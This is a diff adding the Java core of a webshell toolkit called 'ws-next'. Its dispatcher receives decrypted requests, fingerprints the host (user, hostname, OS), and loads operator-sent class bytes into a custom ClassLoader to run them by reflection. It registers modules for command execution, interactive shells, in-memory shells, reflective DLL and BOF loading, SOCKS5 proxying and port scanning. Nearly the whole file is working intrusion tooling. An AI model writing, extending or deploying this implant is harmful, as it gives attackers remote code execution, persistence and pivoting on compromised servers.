@@ -1,0 +1,540 @@
+package wsnext;
+
+import java.lang.reflect.Method;
+import java.net.InetAddress;
+import java.util.ArrayList;
+import java.util.LinkedHashMap;
+import java.util.List;
+import java.util.Map;
+
+/**
+ * ws-next native runtime (protocol WSNP v1).
+ *
+ * Transport-agnostic: the generated server template passes the decrypted request bytes
+ * to {@link #dispatch(byte[])} and echoes back the returned JSON bytes.
+ *
+ * Protocol (UTF-8 JSON):
+ *   request : {"v":1,"id":<any>,"op":"ping"|"call", ...}
+ *   ping    : {"op":"ping"} -> data: {runtime, version, os, arch, user, hostname, javaVersion, modules}
+ *   call    : {"op":"call","module":"cmdexec","method":"exec","args":{...}}
+ *             -> data: module return value
+ *
+ * Only the tiny dispatcher lives in the payload; each `call` carries the module class
+ * bytes (hex) which are defined once per module in the runtime ClassLoader, like a
+ * classic dynamic payload.
+ *
+ * Modules are ordinary Java classes with a public method taking a Map and returning a
+ * JSON-serialisable object (Map / List / String / Number / Boolean / byte[]).
+ */
+public class WsRuntime {
+
+    public static final int PROTOCOL_VERSION = 1;
+
+    private static final Map<String, Class<?>> MODULES = new LinkedHashMap<String, Class<?>>();
+    private static final Map<String, String> MODULE_CLASSES = new LinkedHashMap<String, String>();
+    private static final WsClassLoader LOADER = new WsClassLoader();
+
+    public static final class WsClassLoader extends ClassLoader {
+        public WsClassLoader() {
+            super(WsRuntime.class.getClassLoader());
+        }
+
+        public Class<?> define(String name, byte[] bytes) {
+            return defineClass(name, bytes, 0, bytes.length);
+        }
+    }
+
+    static {
+        MODULE_CLASSES.put("info", "wsnext.modules.Info");
+        MODULE_CLASSES.put("cmdexec", "wsnext.modules.CmdExec");
+        MODULE_CLASSES.put("fileman", "wsnext.modules.FileMan");
+        MODULE_CLASSES.put("interactive_shell", "wsnext.modules.InteractiveShell");
+        MODULE_CLASSES.put("tcp_proxy", "wsnext.modules.TcpProxy");
+        MODULE_CLASSES.put("zip", "wsnext.modules.ZipModule");
+        MODULE_CLASSES.put("database", "wsnext.modules.DatabaseModule");
+        MODULE_CLASSES.put("coderunner", "wsnext.modules.CodeRunner");
+        MODULE_CLASSES.put("jvm_process", "wsnext.modules.JvmProcess");
+        MODULE_CLASSES.put("taskmanager", "wsnext.modules.TaskManagerModule");
+        MODULE_CLASSES.put("memoryspider", "wsnext.modules.MemorySpider");
+        MODULE_CLASSES.put("bof", "wsnext.modules.BofModule");
+        MODULE_CLASSES.put("reflective_dll", "wsnext.modules.ReflectiveDllModule");
+        MODULE_CLASSES.put("memshell", "wsnext.modules.MemshellModule");
+        MODULE_CLASSES.put("screen", "wsnext.modules.ScreenModule");
+        MODULE_CLASSES.put("portscan", "wsnext.modules.PortScanModule");
+        MODULE_CLASSES.put("socks5", "wsnext.modules.Socks5Module");
+    }
+
+    /** Entry point: request JSON bytes -> response JSON bytes. */
+    public static byte[] dispatch(byte[] request) {
+        Object id = null;
+        if (request == null || request.length == 0) {
+            return error(null, "BAD_REQUEST", "empty request", null);
+        }
+        try {
+            Map<String, Object> req = Json.parseObject(new String(request, "UTF-8"));
+            id = req.get("id");
+            String op = str(req.get("op"));
+            if ("ping".equals(op)) {
+                return ok(id, ping());
+            }
+            if ("call".equals(op)) {
+                return call(id, req);
+            }
+            return error(id, "BAD_OP", "unknown op: " + op, null);
+        } catch (IllegalArgumentException bad) {
+            return error(id, "BAD_REQUEST", describe(bad), null);
+        } catch (Throwable t) {
+            return error(id, "INTERNAL", describe(t), null);
+        }
+    }
+
+    private static Map<String, Object> ping() {
+        Map<String, Object> out = new LinkedHashMap<String, Object>();
+        out.put("runtime", "java");
+        out.put("version", Integer.valueOf(PROTOCOL_VERSION));
+        out.put("os", System.getProperty("os.name", "") + " " + System.getProperty("os.version", ""));
+        out.put("arch", System.getProperty("os.arch", ""));
+        out.put("user", System.getProperty("user.name", ""));
+        String host = "";
+        try {
+            host = InetAddress.getLocalHost().getHostName();
+        } catch (Throwable ignore) {
+        }
+        out.put("hostname", host);
+        out.put("javaVersion", System.getProperty("java.version", ""));
+        out.put("modules", new ArrayList<String>(MODULE_CLASSES.keySet()));
+        return out;
+    }
+
+    private static byte[] call(Object id, Map<String, Object> req) throws Exception {
+        String module = str(req.get("module"));
+        String method = str(req.get("method"));
+        if (method == null) {
+            method = "handle";
+        }
+        Map<String, Object> args;
+        Object rawArgs = req.get("args");
+        if (rawArgs instanceof Map) {
+            args = castMap(rawArgs);
+        } else {
+            args = new LinkedHashMap<String, Object>();
+        }
+        String className = module == null ? null : (String) MODULE_CLASSES.get(module);
+        if (className == null) {
+            Map<String, Object> extra = new LinkedHashMap<String, Object>();
+            extra.put("module", module);
+            return error(id, "MODULE_NOT_FOUND", "unknown module: " + module, extra);
+        }
+        Class<?> cls = MODULES.get(module);
+        if (cls == null) {
+            String data = str(req.get("data"));
+            if (data == null || data.length() == 0) {
+                Map<String, Object> extra = new LinkedHashMap<String, Object>();
+                extra.put("module", module);
+                return error(id, "MODULE_NOT_FOUND", "module data required: " + module, extra);
+            }
+            cls = LOADER.define(className, hexBytes(data));
+            MODULES.put(module, cls);
+        }
+        Object instance = cls.getDeclaredConstructor().newInstance();
+        Object result;
+        try {
+            Method m = cls.getMethod(method, Map.class);
+            result = m.invoke(instance, args);
+        } catch (NoSuchMethodException nsme) {
+            result = invokeFlexible(instance, cls, method, args);
+        }
+        return ok(id, result);
+    }
+
+    /** Fallback reflection: zero-arg methods, Map-compatible single arg, or positional "0","1",... args. */
+    private static Object invokeFlexible(Object instance, Class<?> cls, String method, Map<String, Object> args) throws Exception {
+        Method[] methods = cls.getMethods();
+        for (int i = 0; i < methods.length; i++) {
+            Method m = methods[i];
+            if (!m.getName().equalsIgnoreCase(method)) {
+                continue;
+            }
+            Class<?>[] pt = m.getParameterTypes();
+            if (pt.length == 0) {
+                return m.invoke(instance);
+            }
+            if (pt.length == 1 && pt[0].isAssignableFrom(Map.class)) {
+                return m.invoke(instance, args);
+            }
+        }
+        for (int i = 0; i < methods.length; i++) {
+            Method m = methods[i];
+            if (!m.getName().equalsIgnoreCase(method)) {
+                continue;
+            }
+            Class<?>[] pt = m.getParameterTypes();
+            if (pt.length == 0) {
+                return m.invoke(instance);
+            }
+            if (args.containsKey("0") || args.size() == pt.length) {
+                Object[] values = new Object[pt.length];
+                for (int j = 0; j < pt.length; j++) {
+                    Object raw = args.containsKey(String.valueOf(j)) ? args.get(String.valueOf(j)) : null;
+                    values[j] = convertArg(pt[j], raw);
+                }
+                return m.invoke(instance, values);
+            }
+        }
+        throw new NoSuchMethodException(cls.getName() + "." + method + "(Map)");
+    }
+
+    private static byte[] hexBytes(String hex) {
+        int n = hex.length() / 2;
+        byte[] out = new byte[n];
+        for (int i = 0; i < n; i++) {
+            out[i] = (byte) Integer.parseInt(hex.substring(i * 2, i * 2 + 2), 16);
+        }
+        return out;
+    }
+
+    private static Object convertArg(Class<?> target, Object value) {
+        if (value == null) {
+            return null;
+        }
+        if (target.isInstance(value)) {
+            return value;
+        }
+        String text = String.valueOf(value);
+        if (target == String.class) {
+            return text;
+        }
+        if (target == byte[].class) {
+            try {
+                return Wb64.decode(text);
+            } catch (Throwable ignore) {
+                return text.getBytes();
+            }
+        }
+        if (target == int.class || target == Integer.class) {
+            return Integer.valueOf(text);
+        }
+        if (target == long.class || target == Long.class) {
+            return Long.valueOf(text);
+        }
+        if (target == boolean.class || target == Boolean.class) {
+            return Boolean.valueOf(text);
+        }
+        return value;
+    }
+
+    private static byte[] ok(Object id, Object data) {
+        Map<String, Object> out = new LinkedHashMap<String, Object>();
+        out.put("v", Integer.valueOf(PROTOCOL_VERSION));
+        out.put("id", id);
+        out.put("ok", Boolean.TRUE);
+        out.put("data", data);
+        return toJsonBytes(out);
+    }
+
+    private static byte[] error(Object id, String code, String msg, Map<String, Object> extra) {
+        Map<String, Object> out = new LinkedHashMap<String, Object>();
+        out.put("v", Integer.valueOf(PROTOCOL_VERSION));
+        out.put("id", id);
+        out.put("ok", Boolean.FALSE);
+        out.put("code", code);
+        out.put("err", msg);
+        if (extra != null) {
+            out.putAll(extra);
+        }
+        return toJsonBytes(out);
+    }
+
+    private static byte[] toJsonBytes(Object value) {
+        try {
+            return Json.stringify(value).getBytes("UTF-8");
+        } catch (Throwable t) {
+            return ("{\"v\":1,\"ok\":false,\"code\":\"ENCODE\",\"err\":\"" + describe(t) + "\"}")
+                    .getBytes();
+        }
+    }
+
+    @SuppressWarnings("unchecked")
+    private static Map<String, Object> castMap(Object o) {
+        return (Map<String, Object>) o;
+    }
+
+    private static String str(Object o) {
+        return o == null ? null : String.valueOf(o);
+    }
+
+    public static String describe(Throwable t) {
+        Throwable cur = t;
+        while (cur.getCause() != null && cur.getCause() != cur) {
+            cur = cur.getCause();
+        }
+        return cur.getClass().getSimpleName() + ": " + cur.getMessage();
+    }
+
+    /**
+     * Standalone entry for local testing: reads one JSON request per line from stdin,
+     * writes one JSON response per line to stdout (keeps loaded modules in-process).
+     */
+    public static void main(String[] args) throws Exception {
+        java.io.BufferedReader br = new java.io.BufferedReader(
+                new java.io.InputStreamReader(System.in, "UTF-8"));
+        String line;
+        while ((line = br.readLine()) != null) {
+            if (line.trim().length() == 0) {
+                continue;
+            }
+            byte[] resp = dispatch(line.getBytes("UTF-8"));
+            System.out.println(new String(resp, "UTF-8"));
+            System.out.flush();
+        }
+    }
+
+    // ------------------------------------------------------------------
+    // Minimal JSON reader / writer (no external dependencies)
+    // ------------------------------------------------------------------
+
+    public static final class Json {
+        private final String s;
+        private int i;
+
+        private Json(String s) {
+            this.s = s;
+        }
+
+        public static Map<String, Object> parseObject(String text) {
+            Json p = new Json(text);
+            p.ws();
+            Object v = p.value();
+            if (!(v instanceof Map)) {
+                throw new IllegalArgumentException("JSON object expected");
+            }
+            return castMap(v);
+        }
+
+        public static Object parse(String text) {
+            Json p = new Json(text);
+            p.ws();
+            return p.value();
+        }
+
+        private void ws() {
+            while (i < s.length() && Character.isWhitespace(s.charAt(i))) {
+                i++;
+            }
+        }
+
+        private Object value() {
+            ws();
+            if (i >= s.length()) {
+                throw new IllegalArgumentException("unexpected end of JSON");
+            }
+            char c = s.charAt(i);
+            if (c == '{') {
+                return object();
+            }
+            if (c == '[') {
+                return array();
+            }
+            if (c == '"') {
+                return string();
+            }
+            if (s.startsWith("true", i)) {
+                i += 4;
+                return Boolean.TRUE;
+            }
+            if (s.startsWith("false", i)) {
+                i += 5;
+                return Boolean.FALSE;
+            }
+            if (s.startsWith("null", i)) {
+                i += 4;
+                return null;
+            }
+            return number();
+        }
+
+        private Map<String, Object> object() {
+            Map<String, Object> m = new LinkedHashMap<String, Object>();
+            i++; // {
+            ws();
+            if (i < s.length() && s.charAt(i) == '}') {
+                i++;
+                return m;
+            }
+            while (true) {
+                ws();
+                String k = string();
+                ws();
+                if (s.charAt(i) != ':') {
+                    throw new IllegalArgumentException("JSON missing ':'");
+                }
+                i++;
+                m.put(k, value());
+                ws();
+                char c = s.charAt(i++);
+                if (c == '}') {
+                    return m;
+                }
+                if (c != ',') {
+                    throw new IllegalArgumentException("JSON missing ','");
+                }
+            }
+        }
+
+        private List<Object> array() {
+            List<Object> l = new ArrayList<Object>();
+            i++; // [
+            ws();
+            if (i < s.length() && s.charAt(i) == ']') {
+                i++;
+                return l;
+            }
+            while (true) {
+                l.add(value());
+                ws();
+                char c = s.charAt(i++);
+                if (c == ']') {
+                    return l;
+                }
+                if (c != ',') {
+                    throw new IllegalArgumentException("JSON missing ','");
+                }
+            }
+        }
+
+        private String string() {
+            if (s.charAt(i) != '"') {
+                throw new IllegalArgumentException("JSON string expected");
+            }
+            i++;
+            StringBuilder sb = new StringBuilder();
+            while (i < s.length()) {
+                char c = s.charAt(i++);
+                if (c == '"') {
+                    return sb.toString();
+                }
+                if (c != '\\') {
+                    sb.append(c);
+                    continue;
+                }
+                char e = s.charAt(i++);
+                switch (e) {
+                    case '"': sb.append('"'); break;
+                    case '\\': sb.append('\\'); break;
+                    case '/': sb.append('/'); break;
+                    case 'b': sb.append('\b'); break;
+                    case 'f': sb.append('\f'); break;
+                    case 'n': sb.append('\n'); break;
+                    case 'r': sb.append('\r'); break;
+                    case 't': sb.append('\t'); break;
+                    case 'u':
+                        sb.append((char) Integer.parseInt(s.substring(i, i + 4), 16));
+                        i += 4;
+                        break;
+                    default:
+                        throw new IllegalArgumentException("JSON bad escape \\" + e);
+                }
+            }
+            throw new IllegalArgumentException("JSON unterminated string");
+        }
+
+        private Object number() {
+            int start = i;
+            while (i < s.length()) {
+                char c = s.charAt(i);
+                if ((c >= '0' && c <= '9') || c == '-' || c == '+' || c == '.' || c == 'e' || c == 'E') {
+                    i++;
+                } else {
+                    break;
+                }
+            }
+            String t = s.substring(start, i);
+            if (t.indexOf('.') >= 0 || t.indexOf('e') >= 0 || t.indexOf('E') >= 0) {
+                return Double.valueOf(t);
+            }
+            return Long.valueOf(t);
+        }
+
+        public static String stringify(Object v) {
+            StringBuilder sb = new StringBuilder();
+            write(sb, v);
+            return sb.toString();
+        }
+
+        private static void write(StringBuilder sb, Object v) {
+            if (v == null) {
+                sb.append("null");
+            } else if (v instanceof String) {
+                escape(sb, (String) v);
+            } else if (v instanceof Boolean || v instanceof Number) {
+                sb.append(v.toString());
+            } else if (v instanceof byte[]) {
+                sb.append('"');
+                sb.append(Wb64.encodeToString((byte[]) v));
+                sb.append('"');
+            } else if (v instanceof Map) {
+                sb.append('{');
+                boolean first = true;
+                for (Map.Entry<?, ?> e : ((Map<?, ?>) v).entrySet()) {
+                    if (!first) {
+                        sb.append(',');
+                    }
+                    first = false;
+                    escape(sb, String.valueOf(e.getKey()));
+                    sb.append(':');
+                    write(sb, e.getValue());
+                }
+                sb.append('}');
+            } else if (v.getClass().isArray()) {
+                sb.append('[');
+                int len = java.lang.reflect.Array.getLength(v);
+                for (int i = 0; i < len; i++) {
+                    if (i > 0) {
+                        sb.append(',');
+                    }
+                    Object item = java.lang.reflect.Array.get(v, i);
+                    if (item instanceof Character) {
+                        escape(sb, String.valueOf(item));
+                    } else {
+                        write(sb, item);
+                    }
+                }
+                sb.append(']');
+            } else if (v instanceof Iterable) {
+                sb.append('[');
+                boolean first = true;
+                for (Object item : (Iterable<?>) v) {
+                    if (!first) {
+                        sb.append(',');
+                    }
+                    first = false;
+                    write(sb, item);
+                }
+                sb.append(']');
+            } else {
+                escape(sb, String.valueOf(v));
+            }
+        }
+
+        private static void escape(StringBuilder sb, String s) {
+            sb.append('"');
+            for (int k = 0; k < s.length(); k++) {
+                char c = s.charAt(k);
+                switch (c) {
+                    case '"': sb.append("\\\""); break;
+                    case '\\': sb.append("\\\\"); break;
+                    case '\n': sb.append("\\n"); break;
+                    case '\r': sb.append("\\r"); break;
+                    case '\t': sb.append("\\t"); break;
+                    default:
+                        if (c < 0x20) {
+                            sb.append(String.format("\\u%04x", Integer.valueOf(c)));
+                        } else {
+                            sb.append(c);
+                        }
+                }
+            }
+            sb.append('"');
+        }
+    }
+}
